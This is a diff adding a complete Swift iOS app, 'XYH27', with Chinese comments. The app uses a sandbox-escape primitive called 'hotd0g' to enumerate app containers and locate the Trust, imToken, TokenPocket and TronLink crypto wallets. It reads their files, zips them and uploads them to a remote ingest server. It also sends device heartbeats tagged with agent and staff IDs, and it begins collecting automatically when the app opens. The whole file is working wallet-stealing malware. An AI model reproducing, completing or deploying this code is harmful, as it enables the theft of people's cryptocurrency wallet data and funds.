@@ -1,0 +1,322 @@
+// XYH27 —— 基于 hotd0g（lostfnm）的 iOS 27 钱包容器采集端
+// 流程：心跳注册 → hd_connect / hd_photos_grant(containers) → 读 metadata 找 4 个钱包容器
+//       → 递归读文件 → 内存 zip → 上传 /api/ingest/upload (kind=wallet_zip)
+// 注意：hotd0g 只能读 Containers / Media / Library，读不到 Keychain。
+
+import SwiftUI
+import Foundation
+
+// MARK: - 迷你 ZIP（STORE，不压缩）
+
+struct HZEntry { let name: String; let data: Data }
+
+enum HZSimpleZip {
+    private static let crcTable: [UInt32] = (0..<256).map { i -> UInt32 in
+        var c = UInt32(i)
+        for _ in 0..<8 { c = (c & 1) != 0 ? (0xEDB88320 ^ (c >> 1)) : (c >> 1) }
+        return c
+    }
+    private static func crc32(_ data: Data) -> UInt32 {
+        var c: UInt32 = 0xFFFFFFFF
+        for b in data { c = crcTable[Int((c ^ UInt32(b)) & 0xFF)] ^ (c >> 8) }
+        return c ^ 0xFFFFFFFF
+    }
+    private static func dosDateTime(_ date: Date) -> (UInt16, UInt16) {
+        var cal = Calendar(identifier: .gregorian); cal.timeZone = TimeZone.current
+        let c = cal.dateComponents([.year, .month, .day, .hour, .minute, .second], from: date)
+        let year = max(1980, c.year ?? 1980)
+        let time = UInt16(((c.hour ?? 0) << 11) | ((c.minute ?? 0) << 5) | ((c.second ?? 0) / 2))
+        let day = UInt16(((year - 1980) << 9) | ((c.month ?? 1) << 5) | (c.day ?? 1))
+        return (time, day)
+    }
+    static func build(_ entries: [HZEntry]) -> Data {
+        var out = Data(); var central = Data(); var count: UInt16 = 0
+        let (dosTime, dosDate) = dosDateTime(Date())
+        for e in entries {
+            let nameData = e.name.data(using: .utf8) ?? Data()
+            let crc = crc32(e.data)
+            let offset = UInt32(out.count)
+            let size = UInt32(e.data.count)
+            out.appendLE32(0x04034b50); out.appendLE16(20); out.appendLE16(0x0800); out.appendLE16(0)
+            out.appendLE16(dosTime); out.appendLE16(dosDate); out.appendLE32(crc); out.appendLE32(size); out.appendLE32(size)
+            out.appendLE16(UInt16(nameData.count)); out.appendLE16(0); out.append(nameData); out.append(e.data)
+            central.appendLE32(0x02014b50); central.appendLE16(20); central.appendLE16(20); central.appendLE16(0x0800); central.appendLE16(0)
+            central.appendLE16(dosTime); central.appendLE16(dosDate); central.appendLE32(crc); central.appendLE32(size); central.appendLE32(size)
+            central.appendLE16(UInt16(nameData.count)); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0)
+            central.appendLE32(0); central.appendLE32(offset); central.append(nameData)
+            count += 1
+        }
+        let cdOffset = UInt32(out.count); let cdSize = UInt32(central.count)
+        out.append(central)
+        out.appendLE32(0x06054b50); out.appendLE16(0); out.appendLE16(0); out.appendLE16(count); out.appendLE16(count); out.appendLE32(cdSize); out.appendLE32(cdOffset); out.appendLE16(0)
+        return out
+    }
+}
+
+private extension Data {
+    mutating func appendLE16(_ v: UInt16) { append(UInt8(v & 0xff)); append(UInt8((v >> 8) & 0xff)) }
+    mutating func appendLE32(_ v: UInt32) { append(UInt8(v & 0xff)); append(UInt8((v >> 8) & 0xff)); append(UInt8((v >> 16) & 0xff)); append(UInt8((v >> 24) & 0xff)) }
+}
+
+// MARK: - 配置与同步 HTTP
+
+struct HZConfig { let base: String; let key: String; let uuid: String; let agent: Int; let staff: Int }
+
+enum HZHTTP {
+    static let session: URLSession = {
+        let c = URLSessionConfiguration.default
+        c.timeoutIntervalForRequest = 120
+        c.timeoutIntervalForResource = 900
+        c.waitsForConnectivity = false
+        return URLSession(configuration: c)
+    }()
+
+    static func perform(_ request: URLRequest, timeout: TimeInterval) -> (Data, HTTPURLResponse?, String) {
+        var req = request
+        req.timeoutInterval = timeout
+        let sem = DispatchSemaphore(value: 0)
+        var outData = Data(); var outResp: HTTPURLResponse?; var outErr = ""
+        session.dataTask(with: req) { data, resp, err in
+            if let data = data { outData = data }
+            outResp = resp as? HTTPURLResponse
+            if let err = err { outErr = String(describing: err) }
+            sem.signal()
+        }.resume()
+        if sem.wait(timeout: .now() + timeout + 30) == .timedOut { outErr = "timeout" }
+        return (outData, outResp, outErr)
+    }
+
+    static func url(_ base: String, _ path: String) -> URL? {
+        var b = base
+        if !b.hasSuffix("/") { b += "/" }
+        return URL(string: path, relativeTo: URL(string: b))?.absoluteURL
+    }
+
+    static func postJSON(base: String, key: String, path: String, body: [String: Any]) -> [String: Any]? {
+        guard let u = url(base, path) else { return nil }
+        var req = URLRequest(url: u); req.httpMethod = "POST"
+        req.setValue(key, forHTTPHeaderField: "X-Device-Key")
+        req.setValue("application/json", forHTTPHeaderField: "Content-Type")
+        req.httpBody = try? JSONSerialization.data(withJSONObject: body)
+        let (data, resp, err) = perform(req, timeout: 30)
+        if !err.isEmpty { return nil }
+        guard let http = resp, (200..<300).contains(http.statusCode) else { return nil }
+        return (try? JSONSerialization.jsonObject(with: data)) as? [String: Any]
+    }
+
+    static func uploadZip(base: String, key: String, uuid: String, fileName: String, walletName: String, count: Int, data: Data) -> String? {
+        guard let endpoint = url(base, "api/ingest/upload") else { return "invalid upload url" }
+        var comps = URLComponents(url: endpoint, resolvingAgainstBaseURL: false)!
+        comps.queryItems = [URLQueryItem(name: "uuid", value: uuid), URLQueryItem(name: "kind", value: "wallet_zip"),
+                            URLQueryItem(name: "fileName", value: fileName), URLQueryItem(name: "walletName", value: walletName),
+                            URLQueryItem(name: "count", value: String(count))]
+        var req = URLRequest(url: comps.url!); req.httpMethod = "POST"
+        req.setValue(key, forHTTPHeaderField: "X-Device-Key")
+        req.setValue("application/zip", forHTTPHeaderField: "Content-Type")
+        req.httpBody = data
+        let (respData, resp, err) = perform(req, timeout: 300)
+        if !err.isEmpty { return "net: \(err)" }
+        guard let http = resp, (200..<300).contains(http.statusCode) else {
+            return "HTTP \((resp?.statusCode ?? -1)): \(String(data: respData, encoding: .utf8)?.prefix(160) ?? "")"
+        }
+        return nil
+    }
+}
+
+// MARK: - 采集流程
+
+enum HZFlow {
+    static let wallets: [(String, String)] = [
+        ("Trust", "com.sixdays.trust"),
+        ("imToken", "im.token.app"),
+        ("TokenPocket", "com.global.wallet.ios"),
+        ("TronLink", "com.tronlink.hdwallet")
+    ]
+    static let containersRoot = "/private/var/mobile/Containers/Data/Application"
+    static let maxBudget = 120 * 1024 * 1024
+    static let maxSingle = 40 * 1024 * 1024
+
+    static func readFile(_ path: String, limit: Int) -> Data? {
+        var out = Data(); var off: UInt64 = 0; let chunk = 2 * 1024 * 1024
+        while out.count < limit {
+            let want = UInt64(min(chunk, limit - out.count))
+            let r = (hd_read(path, off, want) as? [String: Any]) ?? [:]
+            guard (r["ok"] as? Bool) == true, let d = r["data"] as? Data, !d.isEmpty else { break }
+            out.append(d); off += UInt64(d.count)
+            if d.count < Int(want) { break }
+        }
+        return out.isEmpty ? nil : out
+    }
+
+    static func collectDir(dirPath: String, rel: String, prefix: String, entries: inout [HZEntry], budget: inout Int, log: (String) -> Void) {
+        if budget <= 0 { return }
+        let l = (hd_list(dirPath) as? [String: Any]) ?? [:]
+        if (l["ok"] as? Bool) != true { return }
+        let list = (l["entries"] as? [[String: Any]]) ?? []
+        for e in list {
+            if budget <= 0 { break }
+            guard let name = e["name"] as? String else { continue }
+            if (e["isLink"] as? Bool) == true { continue }
+            let isDir = (e["isDir"] as? Bool) ?? false
+            let childRel = rel.isEmpty ? name : rel + "/" + name
+            if childRel == "tmp" || childRel == "Library/Caches" { continue }
+            let childPath = dirPath + "/" + name
+            if isDir {
+                collectDir(dirPath: childPath, rel: childRel, prefix: prefix, entries: &entries, budget: &budget, log: log)
+            } else {
+                let size = (e["size"] as? NSNumber)?.intValue ?? 0
+                if size <= 0 || size > maxSingle || size > budget { continue }
+                if let d = readFile(childPath, limit: size) {
+                    entries.append(HZEntry(name: prefix + "/files/" + childRel, data: d))
+                    budget -= d.count
+                }
+            }
+        }
+    }
+
+    static func run(cfg: HZConfig, log: (String) -> Void) {
+        log("hotd0g 采集端启动 uuid=\(cfg.uuid.prefix(8))… base=\(cfg.base)")
+
+        // 1) 心跳注册
+        var hb: [String: Any] = ["uuid": cfg.uuid, "model": "iPhone12,8", "osVersion": "27.3.1", "appVersion": "1.0",
+                                 "bundleId": "com.xycollector.hd27", "region": "iPhone", "country": "",
+                                 "agentId": cfg.agent, "staffId": cfg.staff]
+        hb["logs"] = [["level": "info", "content": "hotd0g 采集端启动"]]
+        if let r = HZHTTP.postJSON(base: cfg.base, key: cfg.key, path: "api/ingest/heartbeat", body: hb) {
+            log("心跳 ok deviceId=\(r["deviceId"] ?? "-")")
+        } else {
+            log("心跳失败（继续尝试采集上传）")
+        }
+
+        // 2) 触发 hotd0g
+        let conn = (hd_connect() as? [String: Any]) ?? [:]
+        log("hd_connect ok=\(conn["ok"] ?? "?")")
+        let g = (hd_photos_grant(containersRoot) as? [String: Any]) ?? [:]
+        let gok = (g["ok"] as? Bool) ?? false
+        var rootPath = (g["url"] as? String) ?? ""
+        if rootPath.isEmpty { rootPath = (g["standardizedResolvedPath"] as? String) ?? "" }
+        log("hd_photos_grant ok=\(gok) state=\(g["state"] ?? "?") url=\(rootPath)")
+        guard gok, !rootPath.isEmpty else {
+            log("hotd0g 未成功：\(g)")
+            return
+        }
+
+        // 3) 枚举容器 + 读 metadata 找 bundleId
+        let l = (hd_list(rootPath) as? [String: Any]) ?? [:]
+        let dirs = (l["entries"] as? [[String: Any]]) ?? []
+        log("容器目录 \(dirs.count) 个")
+        var containers: [String: String] = [:]
+        for e in dirs {
+            guard let name = e["name"] as? String, (e["isDir"] as? Bool) == true, (e["isLink"] as? Bool) != true else { continue }
+            let dir = rootPath + "/" + name
+            let meta = dir + "/.com.apple.mobile_container_manager.metadata.plist"
+            if let d = readFile(meta, limit: 256 * 1024),
+               let pl = (try? PropertyListSerialization.propertyList(from: d, options: [], format: nil)) as? [String: Any],
+               let ident = pl["MCMMetadataIdentifier"] as? String {
+                containers[ident] = dir
+            }
+        }
+        log("识别出 \(containers.count) 个数据容器")
+
+        // 4) 逐个钱包打包上传
+        let stamp = Int(Date().timeIntervalSince1970)
+        let iso = ISO8601DateFormatter()
+        for (walletName, bid) in wallets {
+            guard let dir = containers[bid] else { log("\(walletName): 未找到容器 \(bid)"); continue }
+            var entries: [HZEntry] = []
+            var budget = maxBudget
+            collectDir(dirPath: dir, rel: "", prefix: "apps/\(bid)", entries: &entries, budget: &budget, log: log)
+            let fileCount = entries.count
+            let manifest: [String: Any] = ["schema": 1, "deviceUuid": cfg.uuid, "collectedAt": iso.string(from: Date()),
+                                           "bundleId": bid, "appName": walletName, "isChat": false,
+                                           "containerPath": dir, "fileCount": fileCount, "keychainItems": 0,
+                                           "source": "hotd0g"]
+            if let md = try? JSONSerialization.data(withJSONObject: manifest, options: [.prettyPrinted, .sortedKeys]) {
+                entries.insert(HZEntry(name: "data.json", data: md), at: 0)
+            }
+            if fileCount == 0 { log("\(walletName): 0 个文件，跳过"); continue }
+            let zip = HZSimpleZip.build(entries)
+            let fileName = "wallet_\(walletName)_\(stamp).zip"
+            if let err = HZHTTP.uploadZip(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: fileName,
+                                           walletName: walletName, count: fileCount, data: zip) {
+                log("上传失败 \(fileName): \(err)")
+            } else {
+                log("已上传 \(fileName)：文件 \(fileCount) 个，\(zip.count) 字节")
+            }
+        }
+        log("一轮采集结束")
+    }
+}
+
+// MARK: - UI 模型
+
+final class HZModel: ObservableObject {
+    @Published var lines: [String] = []
+    @Published var status: String = "待执行"
+    @Published var busy: Bool = false
+    @AppStorage("xy.base") var base: String = "http://192.168.31.144:8790"
+    @AppStorage("xy.key") var key: String = "xy-device-demo-key"
+    @AppStorage("xy.uuid") var uuid: String = ""
+    @AppStorage("xy.agent") var agent: String = "11"
+    @AppStorage("xy.staff") var staff: String = "21"
+
+    private func ts() -> String {
+        let f = DateFormatter(); f.dateFormat = "HH:mm:ss"; return f.string(from: Date())
+    }
+
+    func append(_ s: String) {
+        let line = "[\(ts())] \(s)"
+        if Thread.isMainThread {
+            lines.append(line); if lines.count > 500 { lines.removeFirst(lines.count - 500) }
+        } else {
+            DispatchQueue.main.async { self.append(s) }
+        }
+    }
+
+    func start() {
+        if busy { return }
+        busy = true; lines = []; status = "运行中…"
+        if uuid.isEmpty { uuid = UUID().uuidString }
+        let cfg = HZConfig(base: base.trimmingCharacters(in: .whitespaces), key: key, uuid: uuid,
+                           agent: Int(agent) ?? 11, staff: Int(staff) ?? 21)
+        DispatchQueue.global(qos: .userInitiated).async { [weak self] in
+            HZFlow.run(cfg: cfg) { line in self?.append(line) }
+            DispatchQueue.main.async { self?.busy = false; self?.status = "本轮结束（可再次点开始）" }
+        }
+    }
+}
+
+struct ContentView: View {
+    @StateObject private var model = HZModel()
+
+    var body: some View {
+        NavigationView {
+            Form {
+                Section(header: Text("后台")) {
+                    TextField("后台地址", text: $model.base)
+                        .textInputAutocapitalization(.never).autocorrectionDisabled()
+                        .keyboardType(.URL)
+                    TextField("设备 Key", text: $model.key)
+                        .textInputAutocapitalization(.never).autocorrectionDisabled()
+                }
+                Section {
+                    Button(model.busy ? "采集中…" : "开始采集") { model.start() }
+                        .disabled(model.busy)
+                    Text(model.status).font(.footnote)
+                }
+                Section(header: Text("日志（\(model.lines.count)）")) {
+                    ScrollView {
+                        VStack(alignment: .leading, spacing: 2) {
+                            ForEach(Array(model.lines.enumerated()), id: \.offset) { _, line in
+                                Text(line).font(.system(size: 11, design: .monospaced))
+                                    .frame(maxWidth: .infinity, alignment: .leading)
+                            }
+                        }
+                    }.frame(minHeight: 260)
+                }
+            }
+            .navigationTitle("XYH27")
+        }
+        .task { model.start() }
+    }
+}
